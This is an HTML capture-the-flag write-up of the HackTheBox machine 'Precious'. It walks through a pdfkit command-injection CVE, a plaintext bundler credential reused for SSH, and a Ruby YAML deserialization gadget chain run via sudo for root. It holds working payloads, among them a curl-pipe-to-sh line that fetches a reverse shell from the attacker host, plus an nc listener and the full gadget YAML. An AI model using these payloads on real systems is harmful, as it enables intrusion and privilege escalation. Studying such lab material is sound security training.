@@ -1,0 +1,407 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/precious.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Precious - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>Precious</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Precious</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">pdf metadata version fingerprinting</span>
+                    <span class="tag">pdfkit 0.8.6 command injection (cve-2022-25765)</span>
+                    <span class="tag">bundler config credential leak</span>
+                    <span class="tag">sudo ruby script with relative yaml path</span>
+                    <span class="tag">ruby yaml.load deserialization (gem::requirement gadget chain)</span>
+                </div>
+
+                <img src="../../images/hackthebox/precious/index.png" alt="Precious Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. Only SSH on 22 and nginx on 80 are open, and the HTTP server header already mentions <strong>Phusion Passenger</strong>, an application server commonly used for Ruby apps.</p>
+
+                <pre><code># Nmap 7.94SVN scan initiated Thu Oct 22 20:17:32 2026 as: nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- precious.htb
+Nmap scan report for precious.htb (10.129.228.98)
+Host is up (0.15s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1 (protocol 2.0)
+| ssh-hostkey:
+|   3072 84:5e:13:a8:e3:1e:20:66:1d:23:55:50:f6:30:47:d2 (RSA)
+|   256 a2:ef:7b:96:65:ce:41:61:c4:67:ee:4e:96:c7:c8:92 (ECDSA)
+|_  256 33:05:3d:cd:7a:b7:98:45:82:39:e7:ae:3c:91:a6:58 (ED25519)
+80/tcp open  http    nginx 1.18.0
+| http-server-header:
+|   nginx/1.18.0
+|_  nginx/1.18.0 + Phusion Passenger(R) 6.0.15
+| http-methods:
+|_  Supported Methods: GET HEAD POST OPTIONS
+|_http-title: Convert Web Page to PDF
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Thu Oct 22 20:18:18 2026 -- 1 IP address (1 host up) scanned in 45.62 seconds</code></pre>
+
+                <p>Hitting the IP directly redirects to <strong>precious.htb</strong>, so that name goes into <code>/etc/hosts</code>:</p>
+
+                <pre><code>[precious] curl -i 10.129.228.98
+HTTP/1.1 302 Moved Temporarily
+Server: nginx/1.18.0
+Date: Thu, 22 Oct 2026 23:14:49 GMT
+Content-Type: text/html
+Content-Length: 145
+Connection: keep-alive
+Location: http://precious.htb/
+
+&lt;html&gt;
+&lt;head&gt;&lt;title&gt;302 Found&lt;/title&gt;&lt;/head&gt;
+&lt;body&gt;
+&lt;center&gt;&lt;h1&gt;302 Found&lt;/h1&gt;&lt;/center&gt;
+&lt;hr&gt;&lt;center&gt;nginx/1.18.0&lt;/center&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+
+                <p>The vhost confirms the stack with <code>X-Runtime: Ruby</code> and serves a single form, <strong>"Convert Web Page to PDF"</strong>, which takes a URL:</p>
+
+                <pre><code>[precious] curl -i http://precious.htb
+HTTP/1.1 200 OK
+Content-Type: text/html;charset=utf-8
+Content-Length: 483
+Connection: keep-alive
+Status: 200 OK
+X-XSS-Protection: 1; mode=block
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Date: Thu, 22 Oct 2026 23:19:55 GMT
+X-Powered-By: Phusion Passenger(R) 6.0.15
+Server: nginx/1.18.0 + Phusion Passenger(R) 6.0.15
+X-Runtime: Ruby
+
+&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+&lt;head&gt;
+    &lt;title&gt;Convert Web Page to PDF&lt;/title&gt;
+    &lt;link rel="stylesheet" href="stylesheets/style.css"&gt;
+&lt;/head&gt;
+&lt;body&gt;
+    &lt;div class="wrapper"&gt;
+        &lt;h1 class="title"&gt;Convert Web Page to PDF&lt;/h1&gt;
+        &lt;form action="/" method="post"&gt;
+            &lt;p&gt;Enter URL to fetch&lt;/p&gt;&lt;br&gt;
+            &lt;input type="text" name="url" value=""&gt;
+            &lt;input type="submit" value="Submit"&gt;
+        &lt;/form&gt;
+        &lt;h2 class="msg"&gt;&lt;/h2&gt;
+    &lt;/div&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+
+                <h2>Fingerprinting the PDF generator</h2>
+
+                <p>I start a web server on my <code>tun0</code> address and submit it. The box fetches my page and returns a PDF, so the server makes outbound requests to whatever URL I give it.</p>
+
+                <pre><code>POST / HTTP/1.1
+Host: precious.htb
+Content-Length: 39
+Cache-Control: max-age=0
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36
+Origin: http://precious.htb
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://precious.htb/
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
+
+url=http%3A%2F%2F10.10.14.241%3A8000%2F
+
+[precious] python3 -m http.server
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+10.129.228.98 - - [22/Oct/2026 20:22:15] "GET / HTTP/1.1" 200 -</code></pre>
+
+                <p>The PDF metadata names the renderer:</p>
+
+                <pre><code>/Title ()
+/Creator (...wkhtmltopdf 0.12.6)
+/Producer (...Qt 5.12.2)</code></pre>
+
+                <p><code>wkhtmltopdf</code> 0.12.6 has a known SSRF (CVE-2022-35583), but that is just the fetch behaviour I already have. Injecting an <code>&lt;iframe&gt;</code> into the rendered page did not get me anywhere, a timing-based scan of localhost ports through the converter turned up nothing, and Passenger 6.0.15 had no useful public bugs. Going back to the same PDF, there is one more string in it: <strong>"Generated by pdfkit v0.8.6"</strong>. That is the Ruby gem driving <code>wkhtmltopdf</code>, and that version is vulnerable to command injection, <strong>CVE-2022-25765</strong>.</p>
+
+                <h2>Exploitation</h2>
+
+                <h3>pdfkit 0.8.6 command injection (CVE-2022-25765)</h3>
+
+                <p><code>pdfkit</code> is a wrapper: it builds a <code>wkhtmltopdf</code> command line as a string and runs it through the shell. In 0.8.6 the user-supplied URL is placed inside <strong>double quotes</strong> on that command line and is only URI-escaped, never shell-escaped. URI escaping leaves <code>$</code>, <code>(</code> and <code>)</code> alone, and inside double quotes <code>/bin/sh</code> still performs <code>$(...)</code> command substitution. So anything in a <code>$(...)</code> inside the URL runs on the server before <code>wkhtmltopdf</code> even starts (<a href="https://security.snyk.io/vuln/SNYK-RUBY-PDFKIT-2869795">Snyk advisory</a>). The fix in 0.8.7 shell-escapes the URL.</p>
+
+                <p>The advisory's proof of concept uses backticks in a query parameter (<code>?name=#{'%20`sleep 5`'}</code>). That form did not work for me, but the same shape with <code>$(id)</code> did. The trick for getting output back is to point the URL at my own server: the substitution result becomes part of the URL that <code>wkhtmltopdf</code> then requests, so the command output lands in my access log.</p>
+
+                <pre><code>POST / HTTP/1.1
+Host: precious.htb
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/154.0.0.0 Safari/537.36
+Content-Length: 48
+
+url=http://10.10.14.241:8000/?name=#{'%20$(id)'}
+
+[precious] python3 -m http.server
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+10.129.228.98 - - [22/Oct/2026 21:02:29] "GET /?name=%23%7B'%20uid=1001(ruby)%20gid=1001(ruby)%20groups=1001(ruby)'%7D HTTP/1.1" 200 -</code></pre>
+
+                <p>Code execution as <code>ruby</code>. For a shell I serve a reverse shell script (generated from <a href="https://reverse-shell.sh">reverse-shell.sh</a> for <code>10.10.14.241:35337</code>; it tries python, perl, nc and finally <code>/bin/sh</code>) and have the target pipe it into <code>sh</code>:</p>
+
+                <pre><code>url=http://10.10.14.241:8000/?name=#{'%20$(curl%2010.10.14.241:8000/shell.sh|sh;uname%2520-a)'}
+
+[precious] nc -lnvp 35337
+Listening on 0.0.0.0 35337
+Connection received on 10.129.228.98 55412
+/bin/sh: 0: can't access tty; job control turned off
+$ id
+uid=1001(ruby) gid=1001(ruby) groups=1001(ruby)
+$</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>ruby to henry: credentials in the bundler config</h3>
+
+                <p><code>/etc/passwd</code> has two real users besides root, <code>ruby</code> and <code>henry</code>, so the path is ruby, then henry, then root:</p>
+
+                <pre><code>ruby@precious:~/.bundle$ cat /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+gnats:x:41:41:Gnats Bug-Reporting System (admin):/var/lib/gnats:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+_apt:x:100:65534::/nonexistent:/usr/sbin/nologin
+systemd-network:x:101:102:systemd Network Management,,,:/run/systemd:/usr/sbin/nologin
+systemd-resolve:x:102:103:systemd Resolver,,,:/run/systemd:/usr/sbin/nologin
+messagebus:x:103:109::/nonexistent:/usr/sbin/nologin
+sshd:x:104:65534::/run/sshd:/usr/sbin/nologin
+henry:x:1000:1000:henry,,,:/home/henry:/bin/bash
+systemd-timesync:x:999:999:systemd Time Synchronization:/:/usr/sbin/nologin
+systemd-coredump:x:998:998:systemd Core Dumper:/:/usr/sbin/nologin
+ruby:x:1001:1001::/home/ruby:/bin/bash
+_laurel:x:997:997::/var/log/laurel:/bin/false</code></pre>
+
+                <p>The <code>ruby</code> home has a <code>.bundle</code> directory. Bundler stores per-source credentials for private gem servers in <code>~/.bundle/config</code>, and here someone saved henry's username and password for rubygems.org in plain text:</p>
+
+                <pre><code>ruby@precious:~/.bundle$ pwd
+/home/ruby/.bundle
+ruby@precious:~/.bundle$ cat config
+---
+BUNDLE_HTTPS://RUBYGEMS__ORG/: "henry:Q3c1AqGHtoI0aXAYFH"</code></pre>
+
+                <p>The password is reused for henry's system account, so SSH works and the user flag is in henry's home:</p>
+
+                <pre><code>[precious] ssh henry@precious.htb
+The authenticity of host 'precious.htb (10.129.228.98)' can't be established.
+ED25519 key fingerprint is SHA256:1WpIxI8qwKmYSRdGtCjweUByFzcn0MSpKgv+AwWRLkU.
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added 'precious.htb' (ED25519) to the list of known hosts.
+henry@precious.htb's password:
+Linux precious 5.10.0-19-amd64 #1 SMP Debian 5.10.149-2 (2022-10-21) x86_64
+
+The programs included with the Debian GNU/Linux system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+henry@precious:~$ id
+uid=1000(henry) gid=1000(henry) groups=1000(henry)</code></pre>
+
+                <h3>henry to root: YAML.load deserialization through sudo</h3>
+
+                <p>henry can run one Ruby script as root without a password:</p>
+
+                <pre><code>henry@precious:~$ sudo -l
+Matching Defaults entries for henry on precious:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin
+
+User henry may run the following commands on precious:
+    (root) NOPASSWD: /usr/bin/ruby /opt/update_dependencies.rb</code></pre>
+
+                <pre><code>henry@precious:~$ cat /opt/update_dependencies.rb
+# Compare installed dependencies with those specified in "dependencies.yml"
+require "yaml"
+require 'rubygems'
+
+# TODO: update versions automatically
+def update_gems()
+end
+
+def list_from_file
+    YAML.load(File.read("dependencies.yml"))
+end
+
+def list_local_gems
+    Gem::Specification.sort_by{ |g| [g.name.downcase, g.version] }.map{|g| [g.name, g.version.to_s]}
+end
+
+gems_file = list_from_file
+gems_local = list_local_gems
+
+gems_file.each do |file_name, file_version|
+    gems_local.each do |local_name, local_version|
+        if(file_name == local_name)
+            if(file_version != local_version)
+                puts "Installed version differs from the one specified in file: " + local_name
+            else
+                puts "Installed version is equals to the one specified in file: " + local_name
+            end
+        end
+    end
+end</code></pre>
+
+                <p>Two problems combine here. First, <code>File.read("dependencies.yml")</code> uses a <strong>relative path</strong>, so it reads the file from whatever directory I run <code>sudo</code> from, not from <code>/opt</code>. I cannot write to <code>/opt</code>, but I do not need to. Running the script from <code>/opt/sample</code> shows it picking up the sample file there:</p>
+
+                <pre><code>henry@precious:/opt/sample$ pwd
+/opt/sample
+henry@precious:/opt/sample$ ls -la
+total 12
+drwxr-xr-x 2 root root 4096 Oct 26  2022 .
+drwxr-xr-x 3 root root 4096 Oct 26  2022 ..
+-rw-r--r-- 1 root root   26 Sep 22  2022 dependencies.yml
+henry@precious:/opt/sample$ cat dependencies.yml
+yaml: 0.1.1
+pdfkit: 0.8.6
+henry@precious:/opt/sample$ sudo /usr/bin/ruby /opt/update_dependencies.rb
+Installed version differs from the one specified in file: yaml
+Installed version is equals to the one specified in file: pdfkit
+henry@precious:/opt/sample$</code></pre>
+
+                <p>Second, the box runs Ruby 2.7, where <code>YAML.load</code> is the unsafe loader: it honours <code>!ruby/object:</code> tags and instantiates arbitrary classes from the document (only Psych 4 later made <code>load</code> safe by default). That is insecure deserialization, and RubyGems ships a known gadget chain for it (<a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Insecure%20Deserialization/Ruby.md">PayloadsAllTheThings</a>). The chain starts at <code>Gem::Requirement</code>, whose YAML <code>init_with</code> iterates over <code>requirements</code>. That is a <code>Gem::Package::TarReader</code>, which reads a header from a <code>Net::BufferedIO</code>, whose debug logging writes into a <code>Net::WriteAdapter</code>. That adapter calls <code>resolve</code> on a <code>Gem::RequestSet</code>, which does <code>@sets &lt;&lt; @git_set</code>, and <code>@sets</code> is another <code>WriteAdapter</code> pointed at <code>Kernel.system</code>. The net effect is <code>system(git_set)</code> as root.</p>
+
+                <p>I write the payload to <code>/tmp/dependencies.yml</code> with <code>chmod u+s /bin/bash</code> as the command and run the sudo rule from <code>/tmp</code>:</p>
+
+                <pre><code>henry@precious:/tmp$ nano dependencies.yml
+henry@precious:/tmp$ cat dependencies.yml
+---
+- !ruby/object:Gem::Installer
+    i: x
+- !ruby/object:Gem::SpecFetcher
+    i: y
+- !ruby/object:Gem::Requirement
+  requirements:
+    !ruby/object:Gem::Package::TarReader
+    io: &amp;1 !ruby/object:Net::BufferedIO
+      io: &amp;1 !ruby/object:Gem::Package::TarReader::Entry
+         read: 0
+         header: "abc"
+      debug_output: &amp;1 !ruby/object:Net::WriteAdapter
+         socket: &amp;1 !ruby/object:Gem::RequestSet
+             sets: !ruby/object:Net::WriteAdapter
+                 socket: !ruby/module 'Kernel'
+                 method_id: :system
+             git_set: chmod u+s /bin/bash
+         method_id: :resolve
+henry@precious:/tmp$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1234376 Mar 27  2022 /bin/bash</code></pre>
+
+                <p>The script crashes with a <code>TypeError</code> once the chain runs past the <code>system</code> call, but the traceback shows the path it took (<code>requirement.rb</code> to <code>tar_reader.rb</code> to <code>protocol.rb</code> to <code>request_set.rb:388 in resolve</code> to <code>system</code>), and by then the command has already executed:</p>
+
+                <pre><code>henry@precious:/tmp$ sudo /usr/bin/ruby /opt/update_dependencies.rb
+sh: 1: reading: not found
+Traceback (most recent call last):
+	33: from /opt/update_dependencies.rb:17:in `&lt;main&gt;'
+	32: from /opt/update_dependencies.rb:10:in `list_from_file'
+	31: from /usr/lib/ruby/2.7.0/psych.rb:279:in `load'
+	30: from /usr/lib/ruby/2.7.0/psych/nodes/node.rb:50:in `to_ruby'
+	29: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:32:in `accept'
+	28: from /usr/lib/ruby/2.7.0/psych/visitors/visitor.rb:6:in `accept'
+	27: from /usr/lib/ruby/2.7.0/psych/visitors/visitor.rb:16:in `visit'
+	26: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:313:in `visit_Psych_Nodes_Document'
+	25: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:32:in `accept'
+	24: from /usr/lib/ruby/2.7.0/psych/visitors/visitor.rb:6:in `accept'
+	23: from /usr/lib/ruby/2.7.0/psych/visitors/visitor.rb:16:in `visit'
+	22: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:141:in `visit_Psych_Nodes_Sequence'
+	21: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:332:in `register_empty'
+	20: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:332:in `each'
+	19: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:332:in `block in register_empty'
+	18: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:32:in `accept'
+	17: from /usr/lib/ruby/2.7.0/psych/visitors/visitor.rb:6:in `accept'
+	16: from /usr/lib/ruby/2.7.0/psych/visitors/visitor.rb:16:in `visit'
+	15: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:208:in `visit_Psych_Nodes_Mapping'
+	14: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:394:in `revive'
+	13: from /usr/lib/ruby/2.7.0/psych/visitors/to_ruby.rb:402:in `init_with'
+	12: from /usr/lib/ruby/vendor_ruby/rubygems/requirement.rb:218:in `init_with'
+	11: from /usr/lib/ruby/vendor_ruby/rubygems/requirement.rb:214:in `yaml_initialize'
+	10: from /usr/lib/ruby/vendor_ruby/rubygems/requirement.rb:299:in `fix_syck_default_key_in_requirements'
+	 9: from /usr/lib/ruby/vendor_ruby/rubygems/package/tar_reader.rb:59:in `each'
+	 8: from /usr/lib/ruby/vendor_ruby/rubygems/package/tar_header.rb:101:in `from'
+	 7: from /usr/lib/ruby/2.7.0/net/protocol.rb:152:in `read'
+	 6: from /usr/lib/ruby/2.7.0/net/protocol.rb:319:in `LOG'
+	 5: from /usr/lib/ruby/2.7.0/net/protocol.rb:464:in `&lt;&lt;'
+	 4: from /usr/lib/ruby/2.7.0/net/protocol.rb:458:in `write'
+	 3: from /usr/lib/ruby/vendor_ruby/rubygems/request_set.rb:388:in `resolve'
+	 2: from /usr/lib/ruby/2.7.0/net/protocol.rb:464:in `&lt;&lt;'
+	 1: from /usr/lib/ruby/2.7.0/net/protocol.rb:458:in `write'
+/usr/lib/ruby/2.7.0/net/protocol.rb:458:in `system': no implicit conversion of nil into String (TypeError)
+henry@precious:/tmp$ ls -la /bin/bash
+-rwsr-xr-x 1 root root 1234376 Mar 27  2022 /bin/bash</code></pre>
+
+                <p>With the SUID bit set, <code>bash -p</code> keeps the root euid and reads <code>/root/root.txt</code>.</p>
+
+                <pre><code>henry@precious:/tmp$ bash -p
+bash-5.1# id
+uid=1000(henry) gid=1000(henry) euid=0(root) groups=1000(henry)
+bash-5.1#</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Precious</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
